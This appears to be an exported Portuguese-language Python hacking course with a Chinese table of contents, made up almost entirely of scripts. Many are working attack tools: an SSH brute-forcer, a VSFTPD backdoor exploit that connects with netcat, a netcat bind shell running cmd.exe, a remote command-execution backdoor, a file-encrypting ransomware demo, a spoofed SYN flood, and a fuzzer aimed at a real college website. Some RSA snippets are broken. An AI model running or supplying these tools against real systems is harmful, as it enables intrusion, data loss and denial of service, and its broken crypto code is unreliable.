+  md: "# Brute Force SSH\n\n```\n# Paramiko é uma Lib para implementação e gerenciamento\
+    \ de acesso SSH\nimport paramiko\nhost = \"10.0.0.139\"\nusuario = \"mrrobot\"\
+    \nsenhas = [\"root\", \"toor\", \"msfadmin\", \"test123\"]\n#senhas = \"wordlist.txt\"\
+    \n#Cria um objeto para se conectar ao servidor SSH\nconexao = paramiko.SSHClient()\n\
+    #Cria e adiciona chaves para a conexão SSH\nconexao.set_missing_host_key_policy(paramiko.AutoAddPolicy())\n\
+    \n# Aqui eu crio uma variavel wordlist que vai abrir o arquivo wordlist.txt\n\
+    #wordlist = open(senhas, \"r\")\n#for senha in wordlist:\n\n# Um loop para ele\
+    \ testar as senhas dentro do dicionario\nfor senha in senhas:\n    try:\n    \
+    \    #conecta-se ao servidor SSH. Caso não seja possivel conectar por usuario\
+    \ e senha invalido ele gera uma exceção\n        conexao.connect(host, username=usuario,\
+    \ password=senha, timeout=1)\n    #qualquer erro é de bom agrado!\n    except:\n\
+    \        pass\n    else:\n        print(\"User:\", usuario)\n        print(\"\
+    Pass:\", senha)\n        break\n    finally:\n        conexao.close()\n```"
+  merge: -1
+  pgno: 24
+- img_proc: true
+  md: "# Portscanner\n\n```\nimport socket\n\nalvo = input(\"Digite o IP: \")\n\n\
+    for porta in range(1, 65535):\n\n    cliente = socket.socket()\n    cliente.settimeout(0.05)\n\
+    \n    if cliente.connect_ex((alvo,porta)) == 0:\n        print(\"A porta esta\
+    \ aberta --->\", porta)\n```"
+  merge: -1
+  pgno: 25
+- img_proc: true
+  md: "# Using regex to read logfile\n\n```\nimport re\n\nlogfile=\"sample-log.log\"\
+    \n\n#logreg=\"\\d{1,3}.\\d{1,3}.\\d{1,3}.\\d{1,3}.\\d{1,3}.\\d{1,3}\"\nlogreg2=\"\
+    https?://(?:[-\\w.]|(?:%[\\da-fA-Z]{2}))+\"\n\nwith open(logfile) as f:\n    fread\
+    \ = f.read()\n    ipinfo = re.findall(logreg2, fread)\n    print(ipinfo)\n```"
+  merge: -1
+  pgno: 26
+- img_proc: true
+  md: "# Scapy ping\n\n```\nfrom scapy.all import *\n\nendereco = input(\"Digite o\
+    \ IP: \")\n\nip = IP()\nping = ICMP()\nip.destino = endereco\nreply = sr1(ip/ping)\n\
+    if reply.ttl < 65:\n    os = \"Linux\"\nelse:\n    os = \"Windows\"\nprint(\"\
+    O sistema alvo é: \" + os)\n```"
+  merge: -1
+  pgno: 27
+- img_proc: true
+  md: "# Create Socket\n\n```\nimport socket\nimport os\n\nHOST = \"10.0.0.115\"\n\
+    PORT = 4231\n\nwith socket.socket(socket.AF_INET, socket.SOCK_STREAM) as s:\n\
+    \    s.bind((HOST, PORT))\n    s.listen()\n\n    con, end = s.accept()\n\n   \
+    \ with con:\n        print(f\"Conectado um dispositivo {end}\")\n        os.system(\"\
+    nc -nvlp 4444 -e cmd.exe\")\n        while True:\n            data = con.recv(1024)\n\
+    \            if not data:\n                break\n            con.sendall(data)\n\
+    ```"
+  merge: -1
+  pgno: 28
+- img_proc: true
+  md: '# VSFTPD Exploit
+
+
+    ```
+
+    import socket,os
+
+
+    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+
+    s.connect(("10.0.0.139", 21))
+
+    r = s.recv(1024)
+
+    s.send(b"USER test:)\r\n")
+
+    s.send(b"PASS 1234\r\n")
+
+    print("Explorando...")
+
+    os.system("nc -nv 10.0.0.139 6200")
+
+    ```'
+  merge: -1
+  pgno: 29
+- img_proc: true
+  md: '# Part 4'
+  merge: -1
+  pgno: 30
+- img_proc: true
+  md: "# Backdoor Server/Client\n\n```\nimport socket\n\nHOST = '10.0.0.130'\nPORT\
+    \ = 4231\n\nserver = socket.socket()\n\nserver.bind((HOST, PORT))\nprint(\"Servidor\
+    \ iniciado\")\nprint(\"Aguardando cliente se conectar\")\n\nserver.listen(1)\n\
+    \nclient, client_end = server.accept()\nprint(f\"{client_end} cliente conectado\
+    \ no servidor\")\n\nwhile True:\n    command = input('Insira os comandos: ')\n\
+    \    command = command.encode()\n    client.send(command)\n    print('Comando\
+    \ enviado')\n    saida = client.recv(1024)\n    saida = saida.decode(encoding='iso8859-1')\n\
+    \    print(f\"Saida: {saida}\")\n```\n\n```\nimport socket\nimport subprocess\n\
+    \nREMOTE_HOST = '10.0.0.130'\nREMOTE_PORT = 4231\n\nclient = socket.socket()\n\
+    print(\"Iniciando conexao....\")\n\nclient.connect((REMOTE_HOST, REMOTE_PORT))\n\
+    print(\"Conexao iniciada\")\n\nwhile True:\n    print(\"Aguardando os comandos\"\
+    )\n    comando = client.recv(1024)\n    comando = comando.decode()\n\n    op =\
+    \ subprocess.Popen(comando, shell=True, stderr=subprocess.PIPE, stdout=subprocess.PIPE)\n\
+    \n    saida = op.stdout.read()\n    erro_saida = op.stderr.read()\n    print(\"\
+    Enviando a resposta\")\n    client.send(saida + erro_saida)\n```"
+  merge: -1
+  pgno: 31
+- img_proc: true
+  md: "# Burp Suite Plugin #1\n\n```\n# -*- coding: utf-8 -*-\nfrom burp import IBurpExtender\n\
+    from java.io import PrintWriter\nfrom java.lang import RuntimeException\n\nclass\
+    \ BurpExtender(IBurpExtender):\n\n    def registerExtenderCallbacks(self, callbacks):\n\
+    \n        callbacks.setExtensionName(\"Hello World\")\n\n        stdout = PrintWriter(callbacks.getStdout(),\
+    \ True)\n        stderr = PrintWriter(callbacks.getStderr(), True)\n\n       \
+    \ stdout.println(\"Aconteceu uma saida\")\n\n        stderr.println(\"Aconteceu\
+    \ um erro\")\n\n        callbacks.issueAlert(\"Alertas acontecendo\")\n\n    \
+    \    raise RuntimeException(\"Aconteceu uma excessão\")\n```"
+  merge: -1
+  pgno: 32
+- img_proc: true
+  md: "# Burp Suite Plugin #2\n\n```\n# -*- coding: utf-8 -*-\nfrom burp import IBurpExtender\n\
+    from java.io import PrintWriter\nfrom java.lang import RuntimeException\n\nclass\
+    \ BurpExtender(IBurpExtender):\n\n    def registerExtenderCallbacks(self, callbacks):\n\
+    \n        callbacks.setExtensionName(\"Hello World 2\")\n\n        for x in xrange(1,100):\n\
+    \            string = \"hello \" + str(x)\n            callbacks.printOutput(string)\n\
+    \        return\n```"
+  merge: -1
+  pgno: 33
+- img_proc: true
+  md: "# Burp Suite Plugin #3\n\n```\n# -*- coding: utf-8 -*-\n\nfrom burp import\
+    \ IBurpExtender\n\nfrom burp import IHttpListener\nfrom java.io import PrintWriter\n\
+    \nHOST_FROM = \"10.0.0.139\"\n\nHOST_TO = \"www.pudim.com.br\"\n\nclass BurpExtender(IBurpExtender,\
+    \ IHttpListener):\n\n    def registerExtenderCallbacks(self, callbacks):\n   \
+    \     self._helpers = callbacks.getHelpers()\n\n        callbacks.setExtensionName(\"\
+    Redirect\")\n\n        self.stdout = PrintWriter(callbacks.getStdout(), True)\n\
+    \        self.stdout.println(\"Debug esta habilitado\")\n\n        callbacks.registerHttpListener(self)\n\
+    \n    def processHttpMessage(self, toolFlag, messageIsRequest, messageInfo):\n\
+    \n        self.stdout.println(\"Debug: Ele esta entrando na funcao processHttpMessage\"\
+    )\n\n        if not messageIsRequest:\n            self.stdout.println(\"Debug:\
+    \ Isso não é uma requisicao valida\")\n            return\n\n        if not messageIsRequest:\n\
+    \            self.stdout.println(\"Debug: Isso não é uma requisicao valida\")\n\
+    \            return\n\n        httpService = messageInfo.getHttpService()\n  \
+    \      self.stdout.print(\"Debug: Entrando no httpservice\")\n        self.stdout.println(httpService)\n\
+    \        self.stdout.print(\"Debug: Entrando no httpservice.gethost()\")\n   \
+    \     self.stdout.println(httpService.getHost())\n        self.stdout.print(\"\
+    Debug: Entrando na HOST_TO\")\n        self.stdout.println(HOST_TO)\n        self.stdout.print(\"\
+    Debug: Entrando no HOST_FROM\")\n        self.stdout.println(HOST_FROM)\n\n  \
+    \      if(HOST_FROM == httpService.getHost()):\n            self.stdout.println(\"\
+    Debug: HOST_TO e HOST_FROM são os mesmos IPs\")\n            messageInfo.setHttpService(self._helpers.buildHttpService(HOST_TO,\
+    \ httpService.getPort(), httpService.getProtocol()))\n            self.stdout.println(\"\
+    Debug: Se o HOST_FROM for diferente mude para o HOST_TO\")\n            self.stdout.println(httpService)\n\
+    ```"
+  merge: -1
+  pgno: 34
+- img_proc: true
+  md: "# Web Fuzzing\n\n```\nimport requests\n\nimport io\n\nfrom fake_useragent import\
+    \ UserAgent\n\nua = UserAgent()\n\nuser_agent = ua.random\n\nhost=\"https://www.faculdadevincit.edu.br/\"\
+    \n\nword = 'wordlist.txt'\n\nwith open(word) as wl:\n    line = wl.readline()\n\
+    \n    while line:\n        combinar = host+line.strip()\n        r = requests.get(combinar,\
+    \ headers={'User-Agent': user_agent})\n        if r.status_code == 200:\n    \
+    \        print(combinar)\n        line = wl.readline()\n```"
+  merge: -1
+  pgno: 35
+- img_proc: true
+  md: "# Cloning website\n\n```\nfrom pywebcopy import save_webpage\n\nkwargs = {'project_name':\
+    \ 'uniciv site'}\n\nsave_webpage(\n    url='https://tcm-sec.com/',\n    project_folder='pycopy/',\n\
+    \    **kwargs\n    )\n```"
+  merge: -1
+  pgno: 36
+- img_proc: true
+  md: '# Ransomware Create
+
+
+    ```
+
+    import os
+
+    import pyaes
+
+
+    file_name = "arquivotest.txt"
+
+    file = open(file_name, "rb")
+
+    file_data = file.read()
+
+    file.close()
+
+
+    os.remove(file_name)
+
+
+    key = b"blackhatpythoncs"
+
+    aes = pyaes.AESModeOfOperationCTR(key)
+
+
+    crypto_data = aes.encrypt(file_data)
+
+
+    new_file = file_name + ".hacked"
+
+    new_file = open(f''{new_file}'', "wb")
+
+    new_file.write(crypto_data)
+
+    new_file.close()
+
+    ```
+
+
+    ```
+
+    import os
+
+    import pyaes
+
+
+    file_name = "arquivotest.txt.hacked"
+
+    file = open(file_name, "rb")
+
+    file_data = file.read()
+
+
+    key = b"blackhatpythoncs"
+
+    aes = pyaes.AESModeOfOperationCTR(key)
+
+    decrypt_data = aes.decrypt(file_data)
+
+
+    new_file = "decrypt.txt"
+
+    new_file = open(f''{new_file}'', "wb")
+
+    new_file.write(decrypt_data)
+
+    new_file.close()
+
+    ```'
+  merge: -1
+  pgno: 37
+- img_proc: true
+  md: "# HTTP Methods\n\n```\n# Importar a biblioteca requests\nimport requests\n\
+    # passar uma variavel com o host\nhost = \"http://testphp.vulnweb.com/\"\n# passar\
+    \ os métodos existentes\nmetodos = ['OPTIONS', 'GET', 'POST', 'DELETE', 'TRACE',\
+    \ 'CONNECT']\n# Criar um for loop para ele testar cada metodo\nfor metodo in metodos:\n\
+    \    # vai validar cada metodo existente para ver se funciona no host\n    resposta\
+    \ = requests.request(metodo, host)\n    print(metodo, \"->\", resposta.reason)\n\
+    ```"
+  merge: -1
+  pgno: 38
+- img_proc: true
+  md: "# Disassembler\n\n```\n#pip install pyelftools\n# import os modulos ELFFile\
+    \ para analisar arquivos ELF\nfrom elftools.elf.elffile import ELFFile\n# E o\
+    \ modulo capstone que ajuda no disassembler\nfrom capstone import *\n\nprint(\"\
+    JOAS ANTONIO\")\n# Abaixo seleciono o arquivo que ele vai abrir e ler\nwith open('.\\\
+    test.elf', 'rb') as f:   #change the file name to what you are performing reverse\
+    \ engineering\n    # aqui ele vai abrir o arquivo elffile\n    elf = ELFFile(f)\n\
+    \    # coleta seção .text que retorna os trechos relacionados a código\n    code\
+    \ = elf.get_section_by_name('.text')\n    # é a referência à instrução que um\
+    \ determinado processador possui para conseguir realizar determinadas tarefas.\n\
+    \    ops = code.data()               # retorna uma bytestring com os opcodes\n\
+    \    # Se esta seção aparecer na imagem de memória de um processo, este membro\
+    \ contém o endereço no qual o primeiro byte da seção deve residir.\n    addr =\
+    \ code['sh_addr']          # endereço inicial de `.text`\n    # Definição da arquitetura\
+    \ da aplicação, seja ela compilada em x86 ou x64\n    md = Cs(CS_ARCH_X86, CS_MODE_64)\n\
+    \    for i in md.disasm(ops, 0x7aa):     #  percorrendo cada opcode\n        #\
+    \ Aqui ele vai trazer opcodes, seja endereços de memória\n# mnemônicos são usados\
+    \ para especificar um opcode que representa uma instrução de linguagem de máquina\
+    \ completa e operacional\n# Por fim a representação do objeto\n        print(f\"\
+    0x{i.address:x}:\\t{i.mnemonic}\\t{i.op_str}\") #retornando cada opcode, endereço,\
+    \ string e menomonic que são as instruções\n```"
+  merge: -1
+  pgno: 39
+- img_proc: true
+  md: "# PEfile\n\n```\nimport pefile\n\ndef func1():\n    file = input(\"Nome do\
+    \ arquivo: \")\n    pe = pefile.PE(file)\n    pe.print_info()\n    print(\"e_magic:\
+    \ \" + hex(pe.DOS_HEADER.e_magic))\n\nif __name__ == '__main__':\n    func1()\n\
+    ```"
+  merge: -1
+  pgno: 40
+- img_proc: true
+  md: '# Part 5'
+  merge: -1
+  pgno: 41
+- img_proc: true
+  md: "# RSA Encrypt\n\n```\nimport rsa\n\n# generate public and private keys with\n\
+    # rsa.newkeys method,this method accepts\n# key length as its parameter\n# key\
+    \ length should be atleast 16\npublicKey, privateKey = rsa.newkeys(512)\n\n# this\
+    \ is the string that we will be encrypting\nmessage = \"RSAA_Flag_Secret\"\n\n\
+    # rsa.encrypt method is used to encrypt\n# string with public key string should\
+    \ be\n# encode to byte string before encryption\n# with encode method\nencMessage\
+    \ = rsa.encrypt(message.encode(),\n                        publicKey)\n\nprint(\"\
+    original string: \", message)\nprint(\"encrypted string: \", encMessage)\n\ndecMessage\
+    \ = rsa.decrypt(message, privateKey).decode()\n\nprint(\"decrypted string: \"\
+    , decMessage)\n```"
+  merge: -1
+  pgno: 42
+- img_proc: true
+  md: '# RSA Decode
+
+
+    ```
+
+    #import Crypto
+
+    from Crypto.PublicKey import RSA
+
+    from Crypto import Random
+
+
+    f = open (''encryption.txt'', ''r'')
+
+    message = f.read()
+
+
+    decrypted = key.decrypt(message)
+
+
+    print(''decrypted'', decrypted)
+
+
+    f = open (''encryption.txt'', ''w'')
+
+    f.write(str(message))
+
+    f.write(str(decrypted))
+
+    f.close()
+
+    ```'
+  merge: -1
+  pgno: 43
+- img_proc: true
+  md: "# DDoS\n\n```\nfrom scapy.all import *\nimport threading\ndef flood():\n  \
+    \  #Envia um pacote com a origem randomica para a um alvo na porta 80\n    pacote\
+    \ = IP(src=RandIP(\"*.*.*.*\"), dst=\"10.0.0.139\") / TCP(dport=80)\n    #Envia\
+    \ um pacote após o outro sem nenhum intervalo entre os pacotes com loop infinito\n\
+    \    send(pacote, loop=1, inter=0)\nfor x in range(200):\n    threading.Thread(target=flood).start()\n\
+    ```"
+  merge: -1
+  pgno: 44
+- img_proc: true
+  md: "# Nmap\n\n```\n# pip install python-nmap\nimport nmap\n\n# começar da porta\
+    \ 75\nbegin = 75\nend = 443\ntarget = '127.0.0.1'\n\n# aqui chamamos a funcao\
+    \ do portscanner da biblioteca nmap\nscanner = nmap.PortScanner()\n\n# criamos\
+    \ um for loop para realizar o scanner em cada uma das portas\nfor i in range(begin,end+1):\n\
+    \n    res = scanner.scan(target,str(i))\n\n    res = res['scan'][target]['tcp'][i]['state']\n\
+    \n    print(f'port {i} is {res}.')\n```"
+  merge: -1
+  pgno: 45
+toc:
+- - '#'
+  - 黑客 Python 训练营
+- - '##'
+  - 第一部分
+- - '###'
+  - 输入数据
+- - '###'
+  - 简单计算
+- - '###'
+  - 变量类型
+- - '###'
+  - 列表
+- - '###'
+  - 字典
+- - '###'
+  - 元组
+- - '###'
+  - 条件结构
+- - '###'
+  - 逻辑运算符
+- - '###'
+  - '逻辑运算符 #2'
+- - '###'
+  - 循环结构
+- - '###'
+  - 创建文件
+- - '###'
+  - 简单菜单
+- - '##'
+  - 第二部分
+- - '###'
+  - 异步
+- - '###'
+  - 类
+- - '###'
+  - 异常
+- - '###'
+  - 函数
+- - '###'
+  - 创建钓鱼页面
+- - '###'
+  - 使用Tkinter创建图形用户界面
+- - '###'
+  - Scapy示例
+- - '##'
+  - 第三部分
+- - '###'
+  - 暴力破解 HTTP
+- - '###'
+  - 暴力破解 SSH
+- - '###'
+  - 端口扫描器
+- - '###'
+  - 使用正则表达式读取日志文件
+- - '###'
+  - Scapy ping
+- - '###'
+  - 创建套接字
+- - '###'
+  - VSFTPD 漏洞利用
+- - '##'
+  - 第四部分
+- - '###'
+  - 后门服务器/客户端
+- - '###'
+  - 'Burp Suite 插件 #1'
+- - '###'
+  - 'Burp Suite 插件 #2'
+- - '###'
+  - 'Burp Suite 插件 #3'
+- - '###'
+  - Web 模糊测试
+- - '###'
+  - 克隆网站
+- - '###'
+  - 勒索软件创建
+- - '###'
+  - HTTP 方法
+- - '###'
+  - 反汇编器
+- - '###'
+  - PEfile
+- - '##'
+  - 第5部分
+- - '###'
+  - RSA 加密
+- - '###'
+  - RSA 解密
+- - '###'
+  - DDoS
+- - '###'
+  - Nmap
